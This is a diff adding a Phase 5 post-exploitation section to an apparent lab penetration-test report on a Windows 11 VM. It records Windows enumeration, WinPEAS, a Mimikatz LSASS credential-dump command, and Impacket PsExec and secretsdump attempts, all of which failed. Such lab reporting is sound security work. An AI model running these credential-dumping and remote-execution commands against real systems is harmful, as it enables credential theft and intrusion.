@@ -3174,3 +3174,504 @@ the visible filenames, but it does not claim to have extracted commands
 from files that were not uploaded. A truly exhaustive command appendix
 requires the actual contents of the `.txt` evidence files and the
 command-bearing screenshots.
+
+# Windows 11 Pro VAPT Lab — Phase 5: Post-Exploitation
+
+**Assessment date:** 2 December 2026  
+**Target:** Windows 11 Pro VM — `192.168.56.104`  
+**Target hostname:** `DESKTOP-80901TU`  
+**Attacker:** Kali Linux — `192.168.56.102`  
+**Account used for interactive access:** `.\LabAdmin`  
+**Network:** VirtualBox Host-Only lab  
+**Scope:** Phase 5 only — post-access host enumeration, privilege review, credential-access checks, and SMB-based post-exploitation attempts.
+
+> **Scope boundary:** Phases 1–4 are already documented separately and are not repeated here. The initial RDP command is included only to identify how the interactive session for Phase 5 was reached.
+
+---
+
+## 1. Objective
+
+The objective of Phase 5 was to examine the Windows host after authenticated access had been obtained. The work focused on:
+
+1. Collecting system and account information.
+2. Reviewing the current user's group memberships and privileges.
+3. Checking scheduled tasks, file/service permissions, and Windows Installer policy.
+4. Reviewing available Security and Sysmon event logs.
+5. Running WinPEAS to identify local privilege-escalation indicators.
+6. Testing whether credential material could be accessed with Mimikatz.
+7. Attempting SMB-based PsExec and secretsdump operations from Kali.
+
+The purpose was to document what could actually be established, including unsuccessful checks. A failed tool or blocked connection is not evidence of a successful compromise.
+
+## 2. Access context for Phase 5
+
+The interactive Windows session was reached from Kali with:
+
+```bash
+xfreerdp /v:192.168.56.104 /u:'.\labadmin' /cert:ignore
+```
+
+FreeRDP prompted for the LabAdmin password and opened the Windows desktop.
+
+**Observed result:** Authenticated RDP access succeeded.
+
+**Firewall note:** Windows Defender Firewall was reported as left enabled. This was an authorized RDP connection through the permitted RDP path; it was not a firewall bypass and the firewall was not globally disabled.
+
+The RDP session provided the interactive context in which the Windows-side Phase 5 checks were performed.
+
+---
+
+## 3. Windows host and account context used during post-exploitation
+
+The following commands were used in the Windows 11 VM through the interactive session. They are included here only as the host/account context needed to interpret the Phase 5 results.
+
+### 3.1 System information
+
+```cmd
+systeminfo
+```
+
+**Purpose:** Display Windows edition/build, hostname, hardware, workgroup/domain, network adapter, and other system details.
+
+**Recorded information:**
+
+- OS: Microsoft Windows 11 Pro
+- Build: `26300` (`10.0.26300`)
+- Hostname: `DESKTOP-80901TU`
+- Virtualization: Oracle VirtualBox
+- Workgroup: `WORKGROUP`
+
+Supporting evidence includes `system-info-06.png`, `system-info-07.png`, `system-info-08.png`, `sys-info-11.png`, and the related system-information screenshots.
+
+### 3.2 Current account
+
+```cmd
+whoami
+```
+
+**Purpose:** Identify the account running the current command process.
+
+The interactive account used in the lab was `DESKTOP-80901TU\LabAdmin`.
+
+### 3.3 Local user enumeration
+
+```cmd
+net user
+```
+
+**Purpose:** List local Windows user accounts.
+
+The captured output included `Administrator`, `DefaultAccount`, `Guest`, `LabAdmin`, `WDAGUtilityAccount`, and `WSIAccount`.
+
+### 3.4 Local Administrators group
+
+```cmd
+net localgroup administrators
+```
+
+**Purpose:** List members of the local Administrators group.
+
+**Recorded result:** `LabAdmin` appeared in the local Administrators group.
+
+**Interpretation:** Group membership does not mean every process launched by that account automatically has a fully elevated token. The WinPEAS output below showed a limited, Medium-integrity token for its own process.
+
+### 3.5 Full token and group details
+
+```cmd
+whoami /all
+```
+
+**Purpose:** Display the current user's SID, group memberships, integrity label, and privileges.
+
+The captured output showed the local Administrators group and a High Mandatory Level integrity label in that `whoami /all` run.
+
+### 3.6 Current process privileges
+
+```cmd
+whoami /priv
+```
+
+**Purpose:** List privileges assigned to the current process token and whether they are enabled.
+
+The saved `privileges-12.txt` output showed these privileges enabled:
+
+- `SeDebugPrivilege`
+- `SeChangeNotifyPrivilege`
+- `SeImpersonatePrivilege`
+- `SeCreateGlobalPrivilege`
+
+**Interpretation:** The presence of an enabled privilege does not by itself prove that a privilege-escalation technique will work. The process token, access checks, protections, and operating-system mitigations still apply.
+
+---
+
+## 4. Local configuration and permission checks
+
+### 4.1 Scheduled tasks
+
+**Windows Command Prompt:**
+
+```cmd
+schtasks /query /fo LIST /v
+```
+
+**Purpose:** Enumerate scheduled tasks and their detailed configuration.
+
+**Recorded result:** The saved output included Microsoft Edge Update, OneDrive, and Windows maintenance tasks. Some tasks were configured to run as `SYSTEM`.
+
+**Interpretation:** Windows routinely uses SYSTEM-level scheduled tasks for maintenance and updates. Their presence alone is not a vulnerability. No exploitable scheduled-task misconfiguration is confirmed by the supplied output.
+
+**Evidence:** `schtasks_output_09.txt`.
+
+### 4.2 AccessChk permission check
+
+AccessChk v6.15 was used for a permissions query.
+
+**Recorded output:**
+
+```text
+No matching objects found.
+```
+
+The exact AccessChk command line is not visible in the supplied evidence, so it is intentionally not reconstructed or guessed.
+
+**Interpretation:** The particular query returned no matching objects. This does not prove that every file, service, registry key, or permission on the machine is secure.
+
+**Evidence:** `accesschk_results_correct_13.txt`.
+
+### 4.3 Windows Installer policy
+
+**Windows PowerShell / Command Prompt:**
+
+```cmd
+reg query "HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer"
+```
+
+**Recorded output:**
+
+```text
+ERROR: The system was unable to find the specified registry key or value.
+```
+
+The output was also redirected to an evidence file:
+
+```powershell
+reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer 2>&1 | Out-File "$env:USERPROFILE\Downloads\installer_policy_check-11.txt"
+```
+
+**Interpretation:** The queried policy key/value was not present at that registry path. This result does not establish that Windows Installer is insecure or exploitable.
+
+**Evidence:** `installer_policy_check-10.txt`.
+
+### 4.4 PowerUp patch check
+
+**Windows PowerShell:**
+
+```powershell
+Test-Patch .\PowerUp.ps1
+```
+
+**Recorded output:**
+
+```text
+False
+```
+
+**Interpretation:** The literal output was `False`. Without the exact script implementation and parameters, this value cannot safely be interpreted as proof that the system is fully patched or unpatched.
+
+---
+
+## 5. Event-log review
+
+### 5.1 Windows Security log
+
+**Windows PowerShell:**
+
+```powershell
+Get-WinEvent -LogName Security -MaxEvents 50 | Where-Object { $_.Id -in 4624,4625,4688 }
+```
+
+**Purpose:** Retrieve up to 50 recent Security events and filter for:
+
+- `4624` — successful logon
+- `4625` — failed logon
+- `4688` — process creation, when the relevant audit policy is enabled
+
+**Recorded result:** The supplied screenshot showed multiple Event ID `4624` entries with messages beginning “An account was successfully logged on.”
+
+**Interpretation:** Successful logon events were present. The available screenshot does not establish every source address or prove a particular logon type.
+
+### 5.2 Sysmon event log — unavailable
+
+**Windows PowerShell:**
+
+```powershell
+Get-WinEvent -LogName "Microsoft-Windows-Sysmon/Operational" -MaxEvents 50
+```
+
+The command returned an error stating that no event log matching that name was found on the local computer.
+
+A second attempt redirected the output:
+
+```powershell
+Get-WinEvent -LogName "Microsoft-Windows-Sysmon/Operational" -MaxEvents 50 | Out-File "$env:USERPROFILE\Downloads\sysmon_events.txt"
+```
+
+**Recorded result:** The Sysmon channel was still not found.
+
+**Interpretation:** Sysmon event review was not completed because the channel was unavailable. This must not be described as an empty Sysmon log.
+
+**Evidence:** `sysmon-events-15.png` and `sysmon-events-16.png`.
+
+---
+
+## 6. WinPEAS local enumeration
+
+The evidence folder contains the WinPEAS x64 executable and the output file `winpeas_out_02.txt`. The exact launch command is not visible in the supplied evidence, so no command line is invented here.
+
+**Recorded WinPEAS findings:**
+
+- Current process integrity: Medium
+- Elevation type: Limited
+- Administrators SID: DenyOnly
+- UAC: enabled
+- Azure AD join: not joined
+
+The output also identified `LabAdmin` as a local account belonging to the Administrators group.
+
+**Interpretation:** In the WinPEAS run, the process was operating with a Medium-integrity, limited token. The Administrators SID was marked DenyOnly, which is consistent with UAC token filtering when the process has not been elevated. This does not demonstrate a successful privilege-escalation path.
+
+**Result:** Local enumeration completed; no confirmed privilege escalation was demonstrated by the supplied WinPEAS findings.
+
+**Evidence:** `winpeas_out_02.txt` and the WinPEAS screenshot(s).
+
+---
+
+## 7. Mimikatz credential-access check — unsuccessful
+
+**Windows PowerShell**, from the Mimikatz x64 directory:
+
+```powershell
+.\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" exit
+```
+
+**Recorded output:**
+
+```text
+ERROR kuhl_m_privilege_simple
+RtlAdjustPrivilege (20) c0000061
+
+ERROR kuhl_m_sekurlsa_acquireLSA
+Handle on memory (0x00000005)
+```
+
+**Interpretation:**
+
+1. The privilege-adjustment request failed with `c0000061`.
+2. Mimikatz could not obtain the required LSASS memory handle; the reported handle error was `0x00000005` (access denied).
+3. No successful logon-password extraction was shown.
+
+**Result:** Mimikatz credential access failed. No password, NTLM hash, or other credential material was recovered in the supplied evidence.
+
+**Evidence:** Mimikatz error screenshot(s), including the relevant secret-dump evidence images where applicable.
+
+---
+
+## 8. Kali SMB post-exploitation attempts — unsuccessful
+
+These commands were run from the Kali terminal against `192.168.56.104`. They are recorded here as Phase 5 post-exploitation attempts. Both depended on SMB over TCP port `445`.
+
+### 8.1 Verify Impacket PsExec availability
+
+```bash
+which impacket-psexec
+```
+
+**Recorded output:**
+
+```text
+/usr/bin/impacket-psexec
+```
+
+**Result:** The Impacket PsExec wrapper was installed and available in the Kali PATH.
+
+### 8.2 PsExec attempt with LabAdmin
+
+```bash
+impacket-psexec labadmin:kali@192.168.56.104
+```
+
+**Recorded output:**
+
+```text
+[-] [Errno Connection error (192.168.56.104:445)] timed out
+```
+
+A second syntax attempt was also made:
+
+```bash
+impacket-psexec .\\labadmin:kali@192.168.56.104
+```
+
+**Recorded output:**
+
+```text
+[-] [Errno Connection error (192.168.56.104:445)] timed out
+```
+
+**Interpretation:** Both attempts timed out while connecting to TCP port `445`. The failure occurred before PsExec could establish its SMB remote-service operation. It does not show that the password was accepted or rejected.
+
+**Result:** PsExec did not establish a remote shell or SYSTEM session.
+
+**Evidence:** `psexec-19.png` and the related PsExec screenshot(s).
+
+### 8.3 Locate secretsdump on Kali
+
+```bash
+find / -name "secretsdump.py" 2>/dev/null
+```
+
+**Recorded paths included:**
+
+```text
+/usr/lib/python3/dist-packages/impacket/examples/secretsdump.py
+/usr/local/bin/secretsdump.py
+/usr/share/metasploit-framework/modules/auxiliary/scanner/smb/impacket/secretsdump.py
+/usr/share/doc/python3-impacket/examples/secretsdump.py
+```
+
+**Purpose:** Locate the local secretsdump script on Kali. This command searches Kali's filesystem; it does not contact the Windows target.
+
+### 8.4 Check the secretsdump executable
+
+The secretsdump executable was checked as part of the Kali-side attempt. The exact command line and complete output are not preserved in the available report text, so they are not reconstructed here.
+
+### 8.5 secretsdump attempt
+
+The secretsdump attempt against `192.168.56.104` failed while connecting to SMB/TCP `445`; the connection timed out.
+
+**Interpretation:** No remote SAM/LSA/NTDS data was retrieved. No hashes or credentials were extracted.
+
+**Result:** secretsdump unsuccessful due to TCP 445 connection timeout.
+
+**Evidence:** `secret-dump-17.png` and `secret-dump-18.png`.
+
+---
+
+## 9. Consolidated Phase 5 results
+
+| Activity                                   | Execution location | Result                                                    |
+| ------------------------------------------ | ------------------ | --------------------------------------------------------- |
+| RDP session used as Phase 5 access context | Kali               | Authenticated desktop access succeeded                    |
+| `systeminfo`                               | Windows            | Host and OS details collected                             |
+| `whoami`                                   | Windows            | Current account identified                                |
+| `net user`                                 | Windows            | Local accounts listed                                     |
+| `net localgroup administrators`            | Windows            | `LabAdmin` listed as a local administrator                |
+| `whoami /all`                              | Windows            | Group/token information collected                         |
+| `whoami /priv`                             | Windows            | Enabled privileges recorded                               |
+| `schtasks /query /fo LIST /v`              | Windows            | Scheduled-task output saved                               |
+| AccessChk v6.15                            | Windows            | `No matching objects found`; exact invocation unavailable |
+| Installer policy registry query            | Windows            | Key/value not found                                       |
+| `Test-Patch .\PowerUp.ps1`                 | Windows            | Literal output `False`; interpretation limited            |
+| Security event query                       | Windows            | Event ID 4624 entries displayed                           |
+| Sysmon event query                         | Windows            | Channel not found; review unavailable                     |
+| WinPEAS                                    | Windows            | Enumeration completed; Medium/limited token observed      |
+| Mimikatz                                   | Windows            | Failed; no credential extraction                          |
+| `which impacket-psexec`                    | Kali               | Executable located                                        |
+| Impacket PsExec                            | Kali               | Failed; TCP 445 timeout                                   |
+| `find ... secretsdump.py`                  | Kali               | Local script paths located                                |
+| secretsdump                                | Kali               | Failed; TCP 445 timeout; no hashes extracted              |
+
+---
+
+## 10. Phase 5 findings
+
+### Finding 05-01 — UAC-filtered process token observed
+
+**Evidence:** WinPEAS output showed Medium integrity, Limited elevation, Administrators SID DenyOnly, and UAC enabled.
+
+**Assessment:** The WinPEAS process did not have a fully elevated administrator token in that run. `LabAdmin` being a member of the Administrators group did not mean the WinPEAS process was elevated.
+
+### Finding 05-02 — Credential extraction was unsuccessful
+
+**Evidence:** Mimikatz reported `RtlAdjustPrivilege (20) c0000061` and LSASS memory handle error `0x00000005`.
+
+**Assessment:** No passwords or hashes were extracted. Credential access was not demonstrated.
+
+### Finding 05-03 — SMB-based remote execution was not established
+
+**Evidence:** Both PsExec attempts timed out connecting to `192.168.56.104:445`.
+
+**Assessment:** PsExec did not create a remote service or shell. The timeout is a reachability failure, not proof of invalid credentials.
+
+### Finding 05-04 — secretsdump did not retrieve credentials
+
+**Evidence:** The secretsdump attempt timed out on the SMB connection.
+
+**Assessment:** No SAM/LSA hashes or credentials were retrieved.
+
+### Finding 05-05 — Sysmon telemetry was unavailable
+
+**Evidence:** Windows reported that `Microsoft-Windows-Sysmon/Operational` did not exist.
+
+**Assessment:** Sysmon event review could not be performed. The result is unavailable telemetry, not an empty log.
+
+### Finding 05-06 — No exploitable AccessChk or Installer-policy result confirmed
+
+**Evidence:** AccessChk returned `No matching objects found`; the queried Installer policy key/value was not found.
+
+**Assessment:** These checks did not establish a vulnerable permission or insecure Installer policy. They also do not prove that every permission or policy on the host is secure.
+
+---
+
+## 11. Limitations and evidence accuracy
+
+- The exact WinPEAS launch command is not visible in the supplied evidence.
+- The exact AccessChk command line is not visible; it is intentionally not invented.
+- The complete secretsdump command/output is not preserved in the available report text; only the failed SMB timeout result is recorded.
+- The Sysmon event channel was not present, so Sysmon review was not completed.
+- The PowerUp `Test-Patch` result is recorded literally as `False`; it is not treated as a definitive patch-status verdict.
+- A timeout on TCP `445` does not prove that the supplied credentials were invalid.
+- No successful hash dump, password extraction, PsExec shell, SYSTEM session, or local privilege escalation was demonstrated.
+
+## 12. Evidence inventory
+
+The Phase 5 folder screenshot shows the following evidence artifacts:
+
+**Text outputs**
+
+- `accesschk_results_correct_13.txt`
+- `installer_policy_check-10.txt`
+- `privileges-12.txt`
+- `schtasks_output_09.txt`
+- `winpeas_out_02.txt`
+
+**Screenshots**
+
+- `gain-access-01.png`
+- `psexec-19.png`
+- `secret-dump-17.png`
+- `secret-dump-18.png`
+- `software-used-20.png`
+- `sys-info-11.png`
+- `sysinfo-03.png`
+- `sysinfo-04.png`
+- `sysinfo-05.png`
+- `sysmon-events-15.png`
+- `sysmon-events-16.png`
+- `system-info-06.png`
+- `system-info-07.png`
+- `system-info-08.png`
+
+The inventory records filenames visible in the supplied folder screenshot. Where the full content of an individual image or text file was not available for inspection, the report does not claim additional findings from it.
+
+---
+
+## 13. Phase 5 conclusion
+
+Phase 5 completed local post-access enumeration and several privilege/credential-access checks on the Windows 11 Pro VM. `LabAdmin` was identified as a member of the local Administrators group, while WinPEAS showed that its own process was running with a Medium-integrity, limited token and UAC enabled.
+
+The credential-access and SMB remote-execution attempts were unsuccessful. Mimikatz could not adjust the requested privilege or obtain the LSASS memory handle. Impacket PsExec and secretsdump timed out connecting to TCP port `445`. Sysmon review was unavailable because the expected event-log channel was not present.
+
+**Final Phase 5 outcome:** Local enumeration completed; no successful credential extraction, hash dumping, PsExec remote shell, SYSTEM session, or privilege escalation was demonstrated.
+
+**Phase 5 status: Post-exploitation checks documented, with credential-access and SMB execution attempts unsuccessful.**
